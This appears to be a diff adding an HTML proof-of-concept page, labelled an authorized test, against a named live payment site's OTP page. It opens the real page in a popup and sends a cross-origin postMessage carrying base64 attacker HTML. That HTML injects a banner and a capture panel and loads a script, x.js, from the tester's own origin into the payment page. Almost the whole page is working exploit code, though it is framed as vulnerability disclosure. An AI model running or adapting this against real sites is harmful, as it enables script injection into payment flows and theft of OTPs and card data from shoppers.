@@ -1,0 +1,130 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex,nofollow">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Authorized Security Test - Nykaa Finding #2</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 24px; max-width: 960px; color: #111; }
+  h2 { margin-bottom: 4px; }
+  button { font-size: 15px; padding: 10px 14px; cursor: pointer; margin: 4px 8px 4px 0; }
+  button:disabled { cursor: not-allowed; opacity: .55; }
+  #log { background: #111; color: #7CFC00; padding: 10px; min-height: 96px; white-space: pre-wrap; font: 13px/1.45 Consolas, monospace; }
+  .note { color: #555; }
+  #warn { color: #b00020; font-weight: bold; }
+  ol { line-height: 1.6; }
+  code { background: #f2f2f2; padding: 1px 4px; border-radius: 3px; }
+</style>
+</head>
+<body>
+<h2>Nykaa Finding #2 - Authorized PoC</h2>
+<p class="note">Affected target: <code>https://secure.nykaa.com/otp</code> (official Nykaa production). This page is an independent HTTPS proof origin, as required for a cross-origin <code>postMessage</code> test.</p>
+<p class="note"><strong>Rules:</strong> use canary values only. Do not enter a real OTP, card number, CVV, password, or payment. The captured input is displayed only inside the injected panel and is <strong>not transmitted</strong> anywhere.</p>
+<p id="warn"></p>
+
+<ol>
+  <li>Click <strong>Open Nykaa payment page</strong>. Allow the popup if Chrome blocks it.</li>
+  <li>Wait until the genuine Nykaa <code>/otp</code> page finishes loading.</li>
+  <li>If the injected banner does not appear after 8 seconds, click <strong>Resend test message</strong>.</li>
+  <li>Type any 6 canary digits into the OTP boxes and watch the yellow captured-input panel on the Nykaa page.</li>
+</ol>
+
+<button id="open" type="button">1. Open Nykaa payment page</button>
+<button id="resend" type="button" disabled>Resend test message</button>
+<pre id="log"></pre>
+
+<script>
+  const TARGET = 'https://secure.nykaa.com/otp';
+  // x.js must be served from the same HTTPS origin as this page.
+  const SCRIPT_URL = new URL('x.js', location.href).href;
+  let w = null;
+  let openedAt = 0;
+
+  if (location.protocol !== 'https:') {
+    document.getElementById('warn').textContent =
+      'WARNING: host this page over HTTPS. Nykaa blocks mixed-content scripts, so x.js must also be HTTPS.';
+  }
+
+  function log(m) {
+    const el = document.getElementById('log');
+    el.textContent += '[' + new Date().toLocaleTimeString() + '] ' + m + '\n';
+  }
+
+  document.getElementById('open').onclick = () => {
+    w = window.open(TARGET, 'nykaa_poc');
+    if (!w) {
+      log('Popup was blocked. Allow popups for this site and click again.');
+      return;
+    }
+    openedAt = Date.now();
+    document.getElementById('resend').disabled = false;
+    log('Opened ' + TARGET + ' in a new window.');
+    log('Waiting 7 seconds for the Nykaa SPA to load, then sending the cross-origin LOAD message...');
+    setTimeout(() => {
+      if (!w || w.closed) {
+        log('Popup was closed before the test message was sent.');
+        return;
+      }
+      sendLoad();
+    }, 7000);
+  };
+
+  document.getElementById('resend').onclick = () => {
+    if (!w || w.closed) {
+      log('Popup is closed. Click "Open Nykaa payment page" again.');
+      return;
+    }
+    sendLoad();
+  };
+
+  function sendLoad() {
+    const html =
+      '<div id="artex-marker" style="padding:8px;background:#e8f5e9;font:14px system-ui">ARTEX_LOAD_RENDERED: attacker HTML reached the Nykaa DOM</div>' +
+      '<div id="artex-captured" style="padding:8px;background:#fff3cd;font:14px system-ui">Captured canary input: (none yet - local display only)</div>' +
+      '<div id="artex-sameorigin" style="padding:8px;background:#e3f2fd;font:14px system-ui">Same-origin read: pending</div>' +
+      '<iframe srcdoc="&lt;script src=&quot;' + SCRIPT_URL + '&quot;&gt;&lt;/script&gt;" width="360" height="60" style="border:1px dashed #999"></iframe>';
+
+    const otpData = {
+      token: 'CANARY_TOKEN',
+      sessionRefId: 'CANARY_SESSION',
+      domain: 'canary',
+      paymentGateway: 'CANARY',
+      resendOtpTimer: 30,
+      bankIconUrl: '',
+      networkTypeIconUrl: '',
+      s2sSupported: false,
+      redirectUrl: '',
+      amount: '100',
+      last4: '1111',
+      paymentMode: 'CC',
+      redirectTemplate: btoa(html),
+      orderId: '0',
+      isSavedCard: true
+    };
+    const paymentInfo = {
+      token: 'CANARY_TOKEN',
+      sessionRefId: 'CANARY_SESSION',
+      savedCardDTOList: [],
+      savedCardDTOS: [],
+      paymentMethods: [],
+      cardData: { mode: 'cc', issuer: 'canary', bankName: 'Canary' },
+      paymentAmount: 100,
+      initialOrderAmount: 100,
+      offerData: {}
+    };
+    const applicationData = {
+      deviceType: 'WEBSITE',
+      platform: 'NYKAA',
+      flow: '',
+      isGuest: true,
+      pciEnabled: false
+    };
+
+    w.postMessage({ messageEventName: 'LOAD', data: { otpData, paymentInfo, applicationData } }, '*');
+    log('Sent cross-origin LOAD message with canary redirectTemplate (' + (Date.now() - openedAt) + ' ms after opening).');
+    log('If no red banner appears on the Nykaa page, click Resend test message.');
+  }
+</script>
+</body>
+</html>
